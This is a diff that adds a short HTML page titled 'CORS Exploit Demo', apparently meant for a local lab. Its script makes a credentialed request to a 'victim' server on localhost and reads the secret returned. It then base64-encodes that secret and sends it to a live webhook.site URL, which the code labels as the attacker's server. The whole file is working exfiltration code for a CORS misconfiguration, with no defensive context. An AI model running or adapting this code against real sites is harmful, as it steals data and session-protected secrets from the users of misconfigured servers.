@@ -1,0 +1,23 @@
+
+<!DOCTYPE html>
+<html>
+  <head>
+    <meta charset="UTF-8" />
+    <title>CORS Exploit Demo</title>
+  </head>
+  <body>
+    <h1>CORS Exploit Simulation</h1>
+    <script>
+      // Step 1: Fetch secret from VICTIM vulnerable server
+      fetch("http://localhost:3000/secret", { credentials: "include" })
+        .then(res => res.text())
+        .then(result => {
+          console.log("Victim response:", result);
+
+          // Step 2: Send stolen data to ATTACKER server (Webhook.site)
+          fetch("https://webhook.site/2856fada-13e9-481c-b233-90fba14bc784/secret.html?data=" + btoa(result));
+        })
+        .catch(err => console.error("Fetch error:", err));
+    </script>
+  </body>
+</html>
